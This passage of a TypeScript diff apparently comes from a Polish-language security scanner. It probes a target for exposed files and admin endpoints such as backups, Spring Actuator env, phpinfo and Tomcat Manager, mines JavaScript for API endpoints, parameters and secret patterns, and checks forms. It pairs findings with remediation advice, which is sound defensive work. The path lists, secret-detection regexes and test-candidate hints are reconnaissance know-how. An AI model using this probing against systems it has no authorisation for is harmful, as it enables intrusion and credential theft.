+    action: "Usuń plik z webroota, zablokuj pliki *.sql i backupy, przeanalizuj logi dostępu; zgłoś incydent zgodnie z RODO, jeśli dane zawierały dane osobowe.",
+  },
+  {
+    path: "/backup.zip", severity: "critical", title: "Publiczna paczka backup.zip",
+    re: /^PK[\x03\x04]/,
+    why: "Archiwum backupu może zawierać kod źródłowy, konfigurację z sekretami i dane użytkowników.",
+    action: "Usuń archiwum z produkcji, zablokuj pobieranie backupów, przejrzyj logi i rotuj wszystko, co mogło wyciec.",
+  },
+  {
+    path: "/server-status", severity: "high", title: "Apache mod_status — /server-status",
+    re: /Apache Server Status|Server Version:\s*(?:Apache|[\d.])|Total accesses:/i,
+    why: "Strona statusu Apache ujawnia wersję serwera, aktywne żądania, ścieżki i adresy klientów — pomocne w dalszym rekonesansie i atakach DoS.",
+    action: "Ogranicz /server-status do localhost/allowlisty lub wyłącz mod_status na produkcji; zablokuj w proxy/WAF.",
+  },
+  {
+    path: "/nginx_status", severity: "high", title: "Nginx stub_status — /nginx_status",
+    re: /Active connections:\s*\d+|server accepts handled requests/i,
+    why: "Statystyki Nginx ujawniają liczbę aktywnych połączeń i ruch, co ułatwia profilowanie i ataki wyczerpania zasobów.",
+    action: "Usuń publiczny dostęp do /nginx_status (allow 127.0.0.1; deny all) lub przenieś na port administracyjny.",
+  },
+  {
+    path: "/server-info", severity: "high", title: "Apache mod_info — /server-info",
+    re: /Apache Server Information|Server Settings|Loaded Modules/i,
+    why: "Strona mod_info ujawnia pełną konfigurację, moduły, ścieżki i wersje komponentów Apache.",
+    action: "Wyłącz mod_info na produkcji lub ogranicz do localhost/allowlisty; usuń publiczny dostęp.",
+  },
+  {
+    path: "/phpinfo.php", severity: "high", title: "Publiczne phpinfo()",
+    re: /<title>\s*phpinfo\(\)\s*<\/title>|PHP Version\s*=>\s*[\d.]+/i,
+    why: "phpinfo() ujawnia wersję PHP, załadowane moduły, ścieżki serwera, zmienne środowiskowe i czasem dane dostępowe.",
+    action: "Usuń plik phpinfo.php z produkcji, zablokuj go w regułach; nie pozostawiaj skryptów diagnostycznych na serwerze.",
+  },
+  {
+    path: "/swagger-ui/index.html", severity: "high", title: "Publiczne Swagger UI",
+    re: /Swagger UI|swagger-ui-bundle\.js|swagger-ui\.css/i,
+    why: "Swagger UI ujawnia pełną specyfikację API (endpointy, parametry, modele) i ułatwia testowanie autoryzacji oraz IDOR.",
+    action: "Ogranicz dokumentację API do sieci wewnętrznej/VPN lub wymagaj uwierzytelnienia; wyłącz w produkcji, jeśli nie jest potrzebna.",
+  },
+  {
+    path: "/v3/api-docs", severity: "high", title: "Publiczna specyfikacja OpenAPI (v3/api-docs)",
+    re: /"(?:openapi|swagger)"\s*:\s*"\d/i, rejectHtml: true,
+    why: "Specyfikacja OpenAPI opisuje wszystkie endpointy, parametry i schematy danych — gotowa mapa ataku dla API.",
+    action: "Ogranicz /v3/api-docs i /swagger-ui do środowisk nieprodukcyjnych lub wymagaj auth; usuń z publicznego dostępu.",
+  },
+  {
+    path: "/openapi.json", severity: "high", title: "Publiczna specyfikacja OpenAPI (openapi.json)",
+    re: /"(?:openapi|swagger)"\s*:\s*"\d/i, rejectHtml: true,
+    why: "Plik openapi.json ujawnia kontrakt API: ścieżki, metody, parametry, modele i wymagania autoryzacji.",
+    action: "Zablokuj publiczny dostęp do openapi.json i dokumentacji API; wdróż uwierzytelnianie na endpointach.",
+  },
+  {
+    path: "/actuator", severity: "high", title: "Spring Boot Actuator — publiczne /actuator",
+    re: /"_links"\s*:\s*\{|"self"\s*:\s*\{[^}]*"href"/, rejectHtml: true,
+    why: "Actuator ujawnia listę endpointów zarządzania (env, beans, heapdump, mappings, gateway) — często prowadzi do RCE/wycieku danych.",
+    action: "Ogranicz actuator do localhost/allowlisty lub wyłącz expose w produkcji; zmień management.endpoints.web.exposure.include na minimum i dodaj auth.",
+  },
+  {
+    path: "/actuator/env", severity: "critical", title: "Spring Boot Actuator /env — zmienne środowiskowe",
+    re: /"propertySources"\s*:|"activeProfiles"\s*:/, rejectHtml: true,
+    why: "Endpoint /env ujawnia konfigurację, hasła, klucze API i dane połączeń — bezpośrednia droga do przejęcia systemu.",
+    action: "Zablokuj /actuator/env natychmiast, ogranicz actuator do sieci wewnętrznej, rotuj ujawnione sekrety i sprawdź dostęp do /actuator/heapdump.",
+  },
+  {
+    path: "/actuator/health", severity: "low", title: "Publiczny Spring Boot Actuator /actuator/health",
+    re: /"status"\s*:\s*"(?:UP|DOWN|OUT_OF_SERVICE|UNKNOWN)"/, rejectHtml: true,
+    why: "Health check ujawnia stan usług i czasem szczegóły komponentów (baza, disk, broker) — przydatne przy profilowaniu i atakach dostępności.",
+    action: "Jeśli health musi być publiczny, pokazuj tylko status ogólny (show-details: never) i rozważ osobny port zarządzania.",
+  },
+  {
+    path: "/graphql", severity: "medium", title: "Publiczny endpoint GraphQL",
+    re: /"(?:data|errors)"\s*:\s*[\[{]/, rejectHtml: true,
+    why: "Endpoint GraphQL może umożliwiać introspekcję schematu i nadmiarowe zapytania; częsty problem to brak autoryzacji per pole.",
+    action: "Wyłącz introspekcję w produkcji, ogranicz depth/complexity zapytań, wdróż autoryzację per pole i rate limiting; przetestuj w Burp InQL/Autorize.",
+  },
+  {
+    path: "/WEB-INF/web.xml", severity: "high", title: "Ujawniony deskryptor WEB-INF/web.xml",
+    re: /<web-app[\s>]|<servlet-mapping>|<!DOCTYPE web-app/i,
+    why: "web.xml ujawnia mapowanie servletów, filtry, parametry inicjalizacji i czasem dane konfiguracyjne aplikacji Java.",
+    action: "Zablokuj dostęp do /WEB-INF/ i /META-INF/ w kontenerze/proxy (404/403); popraw konfigurację bezpieczeństwa kontenera.",
+  },
+  {
+    path: "/manager/html", severity: "high", title: "Publiczny Tomcat Manager",
+    re: /Tomcat Web Application Manager|Manager App|<title>\s*Manager/i,
+    why: "Tomcat Manager to panel wdrażania aplikacji; słabe lub domyślne dane logowania oznaczają natychmiastowe RCE.",
+    action: "Ogranicz /manager/html do localhost/allowlisty lub usuń aplikację manager; wymuś silne hasła i MFA na panelu.",
+  },
+  {
+    path: "/debug/pprof/", severity: "high", title: "Publiczne Go pprof — /debug/pprof/",
+    re: /Types of profiles available|goroutine profile|full goroutine stack dump/i,
+    why: "pprof ujawnia profile CPU/heap/goroutine i stosy wywołań, co wycieka strukturę kodu, ścieżki, tokeny i obciąża serwer.",
+    action: "Wyłącz /debug/pprof/ w produkcji lub ogranicz do localhost/sieci administracyjnej (net/http/pprof tylko na osobnym porcie).",
+  },
+  {
+    path: "/metrics", severity: "medium", title: "Publiczne metryki Prometheus /metrics",
+    re: /^# (?:HELP|TYPE) [a-zA-Z_:][\w:]*/m, rejectHtml: true,
+    why: "Metryki ujawniają nazwy usług, wersje, ścieżki, statusy błędów i ruch — pomocne w rekonesansie oraz atakach dostępnościowych.",
+    action: "Ogranicz /metrics do sieci monitoringu (allowlist/VPN) i dodaj uwierzytelnianie lub mTLS.",
+  },
+  {
+    path: "/package.json", severity: "medium", title: "Publiczny package.json",
+    re: /"(?:dependencies|devDependencies|scripts)"\s*:\s*\{/, rejectHtml: true,
+    why: "package.json ujawnia listę zależności i skrypty — pozwala dobrać znane CVE do wersji bibliotek (często bez wersji, ale ujawnia stos).",
+    action: "Usuń package.json z publicznego katalogu lub zablokuj go w regułach serwera; nie publikuj plików projektu w webroocie.",
+  },
+  {
+    path: "/composer.json", severity: "medium", title: "Publiczny composer.json",
+    re: /"require(?:-dev)?"\s*:\s*\{/, rejectHtml: true,
+    why: "composer.json ujawnia zależności PHP (framework, biblioteki) i ich ograniczenia wersji — ułatwia dobór CVE.",
+    action: "Usuń composer.json z webroota lub zablokuj dostęp; publikuj tylko katalog public/.",
+  },
+  {
+    path: "/web.config", severity: "medium", title: "Publiczny plik web.config (IIS/.NET)",
+    re: /<configuration[\s>]|<system\.webServer[\s>]|<connectionStrings[\s>]/i,
+    why: "web.config może ujawniać connection stringi, klucze machineKey, reguły przepisywania i konfigurację IIS.",
+    action: "Zablokuj pobieranie web.config w IIS (request filtering), usuń sekrety z konfiguracji i rotuj connection stringi.",
+  },
+  {
+    path: "/Dockerfile", severity: "medium", title: "Publiczny Dockerfile",
+    re: /(?:^|\n)FROM\s+\S+[\s\S]{0,4000}(?:^|\n)(?:RUN|COPY|ADD|CMD|ENTRYPOINT|WORKDIR)\s+/,
+    why: "Dockerfile ujawnia obraz bazowy, zależności, polecenia budowania, sekrety przekazywane w ARG/ENV i strukturę aplikacji.",
+    action: "Usuń Dockerfile z webroota; nigdy nie przekazuj sekretów przez ARG/ENV w obrazie — używaj build secrets.",
+  },
+  {
+    path: "/docker-compose.yml", severity: "medium", title: "Publiczny docker-compose.yml",
+    re: /^\s*services\s*:\s*$/m, rejectHtml: true,
+    why: "docker-compose.yml ujawnia nazwy usług, obrazy, porty, sieci i czasem hasła/zmienne środowiskowe.",
+    action: "Usuń plik z publicznego katalogu i zablokuj go; przenieś sekrety do menedżera sekretów.",
+  },
+  {
+    path: "/crossdomain.xml", severity: "low", title: "Publiczny crossdomain.xml (Adobe Flash)",
+    re: /<cross-domain-policy[\s>]|allow-access-from/i,
+    why: "Permisywny crossdomain.xml (allow-access-from domain=\"*\") pozwala stronom zewnętrznym odczytywać odpowiedzi z domeny (historyczny wektor, nadal istotny przy starych klientach).",
+    action: "Usuń plik, jeśli nie jest używany, lub ogranicz allow-access-from do zaufanych domen.",
+  },
+];
+function redactExposureSnippet(text: string): string {
+  let out = text.replace(/\s+/g, " ").trim();
+  out = out.replace(/(\b[A-Z][A-Z0-9_]*(?:KEY|SECRET|TOKEN|PASSWORD|PASS|CREDENTIALS?)\s*=\s*)(["']?)([^\s"'&;]{3,})(\2)/g, (_m, p1: string, q: string) => `${p1}${q}[ZREDAGOWANO]${q}`);
+  out = out.replace(/((?:password|passwd|pwd|secret|token|api[_-]?key|apikey|auth|private[_-]?key|access[_-]?key|client[_-]?secret|db_password|db_username|database_url|app_key|jwt_secret|aws_secret_access_key|_authtoken)\s*[:=]\s*)(["']?)([^\s"'&;]{3,})(\2)/gi, (_m, p1: string, q: string) => `${p1}${q}[ZREDAGOWANO]${q}`);
+  out = out.replace(/\b(AKIA|ASIA)[0-9A-Z]{16}\b/g, "$1[ZREDAGOWANO]");
+  out = out.replace(/\b(gh[pousr]_)[A-Za-z0-9]{20,}\b/g, "$1[ZREDAGOWANO]");
+  out = out.replace(/\b(sk_(?:live|test)_)[A-Za-z0-9]{10,}\b/g, "$1[ZREDAGOWANO]");
+  out = out.replace(/eyJ[A-Za-z0-9_-]{10,}\.[A-Za-z0-9_-]{10,}\.[A-Za-z0-9_-]{10,}/g, "[JWT-ZREDAGOWANO]");
+  out = out.replace(/(-----BEGIN [A-Z ]*PRIVATE KEY-----)[\s\S]*?(-----END [A-Z ]*PRIVATE KEY-----)/g, "$1[ZREDAGOWANO]$2");
+  out = out.replace(/((?:https?|ftp|redis|mysql|postgres(?:ql)?|mongodb(?:\+srv)?):\/\/[^:@/\s]+:)[^@/\s]+@/gi, "$1[ZREDAGOWANO]@");
+  return out.slice(0, 320);
+}
+async function addExposureIntel(hostname: string, facts: Facts, out: Card[]): Promise<void> {
+  const host = hostname.replace(/^https?:\/\//i, "").replace(/\/.*$/, "").replace(/:\d+$/, "");
+  let origin = `https://${host}`;
+  try { if (facts.httpFinalUrl) origin = new URL(facts.httpFinalUrl).origin; } catch {}
+  if (!host) return;
+  const isHtml = (body: string) => /^\s*<(?:!doctype\s+html|html|head|body)/i.test(body.slice(0, 500));
+  const results = await mapLimit(EXPOSURE_PROBES, 10, async item => {
+    const url = `${origin}${item.path}`;
+    const hit = await fetchProxiedMatch(url, body => (!item.rejectHtml || !isHtml(body)) && item.re.test(body), 4000, item.maxBytes || 98_304);
+    if (!hit) return null;
+    const m = item.re.exec(hit.body);
+    const start = Math.max(0, (m?.index ?? 0) - 40);
+    const snippet = redactExposureSnippet(hit.body.slice(start, start + 360));
+    const exposure: Exposure = {
+      path: item.path, severity: item.severity, title: item.title,
+      evidence: snippet || "(treść rozpoznana przez walidator)",
+      why: item.why, action: item.action,
+      source: `${hit.source} · walidator treści (proxy nie ujawnia wiarygodnie statusu HTTP)`,
+    };
+    return exposure;
+  });
+  const exposures = results.filter((x): x is Exposure => Boolean(x))
+    .sort((a, b) => SEVERITY_RANK[a.severity] - SEVERITY_RANK[b.severity] || a.path.localeCompare(b.path));
+  if (!exposures.length) return;
+  facts.exposures = exposures;
+  const sevLabel: Record<Exposure["severity"], string> = { critical: "🔴 krytyczny", high: "🟠 wysoki", medium: "🟡 średni", low: "🔵 niski" };
+  const rows: Row[] = [
+    { k: "Zakres", v: `Sprawdzono ${EXPOSURE_PROBES.length} wrażliwych ścieżek na ${origin} przez darmowe proxy CORS (AllOrigins RAW / Codetabs) z limitem czasu 4 s i odczytu ~96 KB. Wynik pojawia się tylko wtedy, gdy treść pasuje do walidatora artefaktu — odrzucamy typowe strony 404 i SPA fallback. Proxy nie ujawnia wiarygodnie kodu statusu, dlatego potwierdź ręcznie (curl/Burp).` },
+  ];
+  for (const e of exposures) {
+    rows.push({
+      k: `${sevLabel[e.severity]} · ${e.path} — ${e.title}`,
+      v: `Dowód (fragment pasujący do walidatora, sekrety zredagowane): ${e.evidence}\nDlaczego to ważne: ${e.why}\nCo zrobić: ${e.action}\nŹródło: ${e.source}`,
+    });
+  }
+  rows.push({
+    k: "Jak potwierdzić bezpiecznie",
+    v: [
+      `1. Potwierdź w Burp Repeaterze lub: curl -skI ${origin}<ścieżka> — obejrzyj status, nagłówki i typ treści.`,
+      "2. Nie pobieraj hurtowo baz, backupów ani danych osobowych — wystarczy pierwszy nagłówek i krótki zredagowany fragment jako dowód.",
+      "3. Publiczne proxy może zwrócić cache/inny wariant odpowiedzi — potwierdź bezpośrednio na celu w zakresie RoE.",
+      "4. Prawdziwe sekrety: natychmiast rotuj klucze, usuń plik z serwera oraz z historii repozytorium i sprawdź logi użycia.",
+      `5. Testuj też warianty ścieżek (np. /.git/config, /.env.bak, /actuator/heapdump, /swagger-ui.html) tylko po potwierdzeniu, że należą do celu i są w zakresie.`,
+    ].join("\n"),
+  });
+  out.push({ title: "🚨 Ujawnione wrażliwe ścieżki / pliki (walidacja treści)", rows });
+}
+function collectSecretsFromText(text: string, limit = 12): string[] {
+  const found: string[] = [];
+  const mask = (s: string) => s.length <= 10 ? `${s.slice(0, 2)}…${s.slice(-2)}` : `${s.slice(0, 5)}…${s.slice(-4)}`;
+  const patterns: Array<[RegExp, string]> = [
+    [/AKIA[0-9A-Z]{16}/g, "AWS Access Key ID"],
+    [/ASIA[0-9A-Z]{16}/g, "AWS STS Access Key ID"],
+    [/AIza[0-9A-Za-z_-]{35}/g, "Google API key"],
+    [/gh[pousr]_[A-Za-z0-9]{36,}/g, "GitHub token"],
+    [/xox[baprs]-[A-Za-z0-9-]{10,}/g, "Slack token"],
+    [/sk_live_[0-9A-Za-z]{16,}/g, "Stripe live secret key"],
+    [/sk_test_[0-9A-Za-z]{16,}/g, "Stripe test secret key"],
+    [/eyJ[A-Za-z0-9_-]{10,}\.[A-Za-z0-9_-]{10,}\.[A-Za-z0-9_-]{10,}/g, "JWT token"],
+    [/-----BEGIN (?:RSA |EC |OPENSSH |DSA )?PRIVATE KEY-----/g, "klucz prywatny"],
+    [/mongodb(?:\+srv)?:\/\/[^\s"'<>]{10,}/gi, "connection string MongoDB"],
+    [/postgres(?:ql)?:\/\/[^\s"'<>]{10,}/gi, "connection string PostgreSQL"],
+    [/mysql:\/\/[^\s"'<>]{10,}/gi, "connection string MySQL"],
+    [/redis:\/\/[^\s"'<>]{8,}/gi, "connection string Redis"],
+  ];
+  for (const [re, label] of patterns) {
+    for (const m of text.matchAll(re)) {
+      if (found.length >= limit) return found;
+      found.push(`${label}: ${mask(String(m[0]))}`);
+    }
+  }
+  const generic = /(?:api[_-]?key|secret[_-]?key|access[_-]?token|auth[_-]?token|client[_-]?secret|password)\s*[:=]\s*["'`]([A-Za-z0-9_\-./+]{12,})["'`]/gi;
+  for (const m of text.matchAll(generic)) {
+    if (found.length >= limit) break;
+    const token = String(m[1] || "");
+    if (found.some(s => s.includes(mask(token)))) continue;
+    found.push(`potencjalny sekret (${String(m[0]).split(/[:=]/)[0].trim()}): ${mask(token)}`);
+  }
+  return found;
+}
+function extractJsEndpoints(body: string): string[] {
+  const set = new Set<string>();
+  for (const m of body.matchAll(/(?:fetch|axios(?:\.(?:get|post|put|delete|patch))?|\.open)\s*\(\s*["'`]([^"'`\s]{2,200})["'`]/g)) set.add(m[1]);
+  for (const m of body.matchAll(/["'`](\/(?:api|v\d|graphql|rest|admin|internal|auth|oauth|upload|download|users?|account|accounts|config|debug|files?|images?|search|login|logout|register|reset|orders?|payments?|webhooks?|health|metrics|actuator|invite|export|import)\/[^"'`\s<>]{1,160})["'`]/gi)) set.add(m[1]);
+  for (const m of body.matchAll(/(?:baseURL|baseUrl|apiUrl|apiURL|api_url|endpoint|url|path)\s*[:=]\s*["'`](\/[^"'`\s<>]{1,160})["'`]/g)) set.add(m[1]);
+  return Array.from(set).filter(s => s && s.length <= 200 && !/^\/\/(?:www\.)?(?:w3|schemas)/i.test(s)).slice(0, 80);
+}
+function extractJsParams(body: string): string[] {
+  const set = new Set<string>();
+  for (const m of body.matchAll(/[?&]([a-zA-Z_][\w.-]{1,30})=/g)) set.add(m[1]);
+  for (const m of body.matchAll(/(?:searchParams|params|query)\.(?:get|set|append|has|delete)\(\s*["']([^"']{1,40})["']/g)) set.add(m[1]);
+  return Array.from(set).filter(s => Boolean(s)).slice(0, 60);
+}
+function extractJsLibs(body: string): Array<{ name: string; version?: string; category: string }> {
+  const defs: Array<[RegExp, string, string]> = [
+    [/jQuery\s+v?(\d+\.\d+(?:\.\d+)?)/i, "jQuery", "Biblioteka JS"],
+    [/Vue(?:\.js)?\s+v?(\d+\.\d+(?:\.\d+)?)/i, "Vue.js", "Framework JS"],
+    [/Angular(?:JS)?\s+v?(\d+\.\d+(?:\.\d+)?)/i, "Angular", "Framework JS"],
+    [/React(?:DOM)?[\/@\s-]v?(\d+\.\d+(?:\.\d+)?)/i, "React", "Framework JS"],
+    [/bootstrap[.\-/]v?(\d+\.\d+(?:\.\d+)?)/i, "Bootstrap", "Biblioteka CSS"],
+    [/lodash[.\-/]v?(\d+\.\d+(?:\.\d+)?)/i, "Lodash", "Biblioteka JS"],
+    [/moment[.\-/]v?(\d+\.\d+(?:\.\d+)?)/i, "Moment.js", "Biblioteka JS"],
+    [/axios[.\-/]v?(\d+\.\d+(?:\.\d+)?)/i, "Axios", "Biblioteka JS"],
+    [/next(?:@|[-/])v?(\d+\.\d+(?:\.\d+)?)/i, "Next.js", "Framework JS"],
+    [/svelte(?:@|[-/])v?(\d+\.\d+(?:\.\d+)?)/i, "Svelte", "Framework JS"],
+    [/d3[.\-/]v?(\d+\.\d+(?:\.\d+)?)/i, "D3.js", "Wizualizacja"],
+    [/three[.\-/]v?(\d+\.\d+(?:\.\d+)?)/i, "Three.js", "Wizualizacja"],
+    [/chart(?:\.js)?[.\-/]v?(\d+\.\d+(?:\.\d+)?)/i, "Chart.js", "Wizualizacja"],
+  ];
+  const out: Array<{ name: string; version?: string; category: string }> = [];
+  for (const [re, name, category] of defs) {
+    const m = re.exec(body);
+    if (m) out.push({ name, version: extractVersion(m[1]), category });
+  }
+  return out;
+}
+/** Bounded analiza same-origin plików JS i podstron: endpointy, parametry, biblioteki, source maps, sekrety, formularze. */
+async function addPageDeepIntel(facts: Facts, out: Card[], originUsed: string, rootBody: string): Promise<void> {
+  const pi = facts.pageInfo;
+  if (!pi) return;
+  let origin = originUsed || `https://${facts.hostname || facts.ip || ""}`;
+  try { if (facts.httpFinalUrl) origin = new URL(facts.httpFinalUrl).origin; else if (originUsed) origin = new URL(originUsed).origin; } catch {}
+  const host = (facts.hostname || "").toLowerCase();
+  const absolute = (value: string) => { try { return new URL(value, origin).toString(); } catch { return ""; } };
+  const sameHost = (value: string) => { try { const h = new URL(value).hostname.toLowerCase(); return !!host && (h === host || h.endsWith(`.${host}`)); } catch { return false; } };
+  const isHtmlBody = (body: string) => /^\s*(?:<!doctype\s+html|<html|<head|<body)/i.test(body.slice(0, 500));
+  const endpointSet = new Set(pi.endpoints || []);
+  const paramSet = new Set(pi.params || []);
+  for (const u of [...(pi.internalLinks || []), ...(pi.assets || [])]) {
+    try { const url = new URL(u); url.searchParams.forEach((_v, k) => { if (k && paramSet.size < 100) paramSet.add(k.slice(0, 40)); }); } catch { /* ignore */ }
+  }
+  const libSet = new Set<string>();
+  const libTechs: Array<{ name: string; version?: string; category: string }> = [];
+
+  const jsUrls = uniq((pi.assets || []).map(absolute).filter(u => u && sameHost(u) && /\.m?js(?:$|[?#])/i.test(u))).slice(0, 6);
+  const jsFetch = await mapLimit(jsUrls, 4, async url => {
+    const hit = await fetchProxiedMatch(url, body => !isHtmlBody(body) && /(?:function|=>|\bvar\s+|\bconst\s+|\blet\s+|window\.|document\.|module\.exports|import\s|export\s)/.test(body.slice(0, 8000)), 6000, 300_000);
+    return { url, hit };
+  });
+  const jsFiles: NonNullable<PageInfo["jsFiles"]> = [];
+  const jsSecrets: string[] = [];
+  for (const { url, hit } of jsFetch) {
+    if (!hit) continue;
+    const body = hit.body;
+    const endpoints = extractJsEndpoints(body);
+    const params = extractJsParams(body);
+    for (const e of endpoints) if (!endpointSet.has(e) && endpointSet.size < 120) endpointSet.add(e);
+    for (const p of params) if (paramSet.size < 100) paramSet.add(p);
+    const libs = extractJsLibs(body);
+    for (const lib of libs) { libSet.add(`${lib.name}${lib.version ? ` ${lib.version}` : ""}`); libTechs.push(lib); }
+    const maps = uniq(Array.from(body.matchAll(/sourceMappingURL=([^\s*"']+)/g)).map(m => { try { return new URL(m[1], url).toString(); } catch { return m[1]; } })).slice(0, 5);
+    if (maps.length) pi.sourceMaps = uniq([...(pi.sourceMaps || []), ...maps]).slice(0, 20);
+    const secrets = collectSecretsFromText(body, 8);
+    const jsName = url.split("/").pop()?.split("?")[0] || url;
+    jsSecrets.push(...secrets.map(s => `${s} (JS: ${jsName})`));
+    jsFiles.push({ url, bytes: body.length, endpoints: endpoints.length, params: params.length, libs: uniq(libs.map(l => `${l.name}${l.version ? ` ${l.version}` : ""}`)), sourceMaps: maps, secrets: secrets.length });
+  }
+  for (const lib of libTechs) addTech(facts, { name: lib.name, version: lib.version, category: lib.category, source: "JS · analiza treści pliku" });
+
+  const seenPaths = new Set<string>();
+  const subCandidates = (pi.internalLinks || []).map(absolute).filter(u => {
+    if (!u || !sameHost(u)) return false;
+    try {
+      const x = new URL(u);
+      if (x.protocol !== "https:" && x.protocol !== "http:") return false;
+      const p = x.pathname;
+      if (!p.startsWith("/")) return false;
+      if (/\.(?:png|jpe?g|gif|svg|webp|ico|css|js|mjs|map|pdf|zip|rar|7z|gz|tar|sql|bak|old|woff2?|ttf|eot|mp4|mp3|avi|mov|docx?|xlsx?|pptx?)$/i.test(p)) return false;
+      if (/^\/(?:logout|signout|log-out|sign-out|cart|checkout)(?:\/|$)/i.test(p)) return false;
+      if (seenPaths.has(p)) return false;
+      seenPaths.add(p);
+      return true;
+    } catch { return false; }
+  }).slice(0, 4);
+  const rootSig = (rootBody || facts.rootHtmlSig || "").trim().slice(0, 400);
+  const subFetch = await mapLimit(subCandidates, 3, async url => {
+    const hit = await fetchProxiedMatch(url, body => (!rootSig || body.trim().slice(0, 400) !== rootSig) && /<html|<!doctype\s+html|<body|<form/i.test(body.slice(0, 2500)), 5500, 200_000);
+    return { url, hit };
+  });
+  const subpages: NonNullable<PageInfo["subpages"]> = [];
+  const subFormFindings: string[] = [];
+  for (const { url, hit } of subFetch) {
+    if (!hit) continue;
+    const parsed = new DOMParser().parseFromString(hit.body, "text/html");
+    const title = parsed.title.replace(/\s+/g, " ").trim().slice(0, 180) || undefined;
+    const subPath = (() => { try { const x = new URL(url); return x.pathname + x.search; } catch { return url; } })();
+    const forms = Array.from(parsed.querySelectorAll("form"));
+    let formsWithPassword = 0;
+    forms.slice(0, 20).forEach((form, fi) => {
+      const method = (form.getAttribute("method") || "GET").toUpperCase();
+      const action = form.getAttribute("action") || "";
+      const inputNames = Array.from(form.querySelectorAll("input, textarea, select")).map(i => (i.getAttribute("name") || "").trim()).filter(Boolean);
+      for (const n of inputNames) if (paramSet.size < 100) paramSet.add(n.toLowerCase().slice(0, 40));
+      const hiddenNames = Array.from(form.querySelectorAll('input[type="hidden"]')).map(i => (i.getAttribute("name") || "").toLowerCase()).filter(Boolean);
+      const hasPassword = !!form.querySelector('input[type="password" i]');
+      if (hasPassword) formsWithPassword++;
+      const csrf = hiddenNames.filter(n => /csrf|xsrf|token|authenticity|nonce|_token|__requestverification/i.test(n));
+      const bits = [`[${subPath}] #${fi + 1} ${method} ${action || "(bieżący URL)"}`];
+      if (hasPassword) bits.push("pole hasła");
+      if (hiddenNames.length) bits.push(`hidden: ${hiddenNames.slice(0, 6).join(", ")}`);
+      if (hasPassword && !csrf.length) bits.push("⚠️ brak widocznego tokenu CSRF w hidden");
+      if (method === "GET" && hasPassword) bits.push("⚠️ formularz hasła metodą GET");
+      if (action && /^http:\/\//i.test(action) && origin.startsWith("https://")) bits.push("⚠️ action po HTTP");
+      subFormFindings.push(bits.join(" · "));
+    });
+    const inputs = parsed.querySelectorAll("input, textarea, select").length;
+    const inlineText = Array.from(parsed.querySelectorAll("script:not([src])")).map(s => s.textContent || "").join("\n");
+    let addedEndpoints = 0;
+    for (const e of extractJsEndpoints(inlineText)) if (!endpointSet.has(e) && endpointSet.size < 120) { endpointSet.add(e); addedEndpoints++; }
+    for (const p of extractJsParams(inlineText)) if (paramSet.size < 100) paramSet.add(p);
+    for (const el of Array.from(parsed.querySelectorAll("script[src], link[href]"))) {
+      const ref = el.getAttribute("src") || el.getAttribute("href") || "";
+      const abs = absolute(ref);
+      if (abs && sameHost(abs) && pi.assets.length < 120 && !pi.assets.includes(abs)) pi.assets.push(abs);
+    }
+    const comments = Array.from(hit.body.matchAll(/<!--([\s\S]*?)-->/g)).map(m => m[1].replace(/\s+/g, " ").trim())
+      .filter(t => t.length >= 6 && t.length <= 300 && /todo|fixme|hack|xxx|internal|staging|debug|admin|password|api|dev\b|remove|secret|token/i.test(t)).slice(0, 4);
+    if (comments.length) pi.comments = uniq([...pi.comments, ...comments]).slice(0, 16);
+    const emails = uniq((hit.body.match(/[A-Z0-9._%+-]+@[A-Z0-9.-]+\.[A-Z]{2,}/gi) || []).map(e => e.toLowerCase())).filter(e => !/\.(?:png|jpe?g|gif|svg|webp|css|js)$/i.test(e)).slice(0, 6);
+    if (emails.length) pi.emails = uniq([...pi.emails, ...emails]).slice(0, 24);
+    subpages.push({ url, title, forms: forms.length, passwordForms: formsWithPassword, inputs, endpoints: addedEndpoints });
+  }
+
+  const beforeEndpoints = new Set(pi.endpoints || []);
+  pi.endpoints = Array.from(endpointSet).slice(0, 120);
+  const newEndpoints = pi.endpoints.filter(e => !beforeEndpoints.has(e));
+  pi.params = Array.from(paramSet).slice(0, 100);
+  pi.jsFiles = jsFiles;
+  pi.jsLibraries = Array.from(libSet);
+  pi.subpages = subpages;
+  if (jsSecrets.length) facts.htmlSecrets = uniq([...(facts.htmlSecrets || []), ...jsSecrets.map(s => s.slice(0, 220))]).slice(0, 40);
+  if (subFormFindings.length) facts.formFindings = uniq([...(facts.formFindings || []), ...subFormFindings]);
+  if (subpages.length) {
+    pi.forms += subpages.reduce((n, s) => n + s.forms, 0);
+    pi.passwordForms += subpages.reduce((n, s) => n + s.passwordForms, 0);
+    pi.inputs = (pi.inputs || 0) + subpages.reduce((n, s) => n + s.inputs, 0);
+  }
+  if (!jsFiles.length && !subpages.length && !newEndpoints.length) return;
+  const rows: Row[] = [];
+  if (jsFiles.length) {
+    rows.push({
+      k: `Przeanalizowane pliki JS (${jsFiles.length}, same-origin)`,
+      v: jsFiles.map(f => `${f.url}\n  ${Math.round(f.bytes / 1024)} KB · endpointy: ${f.endpoints} · parametry: ${f.params} · sekrety: ${f.secrets}${f.libs.length ? ` · biblioteki: ${f.libs.join(", ")}` : ""}${f.sourceMaps.length ? ` · sourceMappingURL: ${f.sourceMaps.join(", ")}` : ""}`).join("\n"),
+    });
+  }
+  if (newEndpoints.length) rows.push({
+    k: `Nowe endpointy / API z JS i podstron (${newEndpoints.length})`,
+    v: `${newEndpoints.slice(0, 60).join("\n")}\n→ Sprawdź autoryzację per obiekt (IDOR/BOLA), walidację parametrów i ukryte metody; w Burpie wyślij do Repeatera z dwoma kontami testowymi (Autorize).`,
+  });
+  if (pi.params?.length) rows.push({
+    k: `Parametry (query/JS/formularze) — łącznie ${pi.params.length}`,
+    v: `${pi.params.slice(0, 80).join(", ")}\n→ Kandydaci do testów: SQLi/XSS/SSRF/NoSQLi (parametry z JS), mass assignment (ukryte pola formularzy), otwarte przekierowania (url/next/return), IDOR (id/user/order).`,
+  });
+  if (libSet.size) rows.push({
+    k: "Biblioteki JS z wersją (z treści plików)",
+    v: `${Array.from(libSet).slice(0, 30).join(", ")}\n→ Stare wersje bibliotek frontendowych mają znane CVE; porównaj z NVD/OSV/Retire.js.`,
+  });
+  if (jsSecrets.length) rows.push({
+    k: "🔑 Potencjalne sekrety w plikach JS (zredagowane)",
+    v: `${uniq(jsSecrets).length} wartości:\n${uniq(jsSecrets).slice(0, 12).join("\n")}\n→ Zweryfikuj ręcznie i rotuj prawdziwe klucze; nie używaj cudzych sekretów.`,
+  });
+  if (subpages.length) {
+    rows.push({
+      k: `Przeanalizowane podstrony (${subpages.length}, ten sam origin)`,
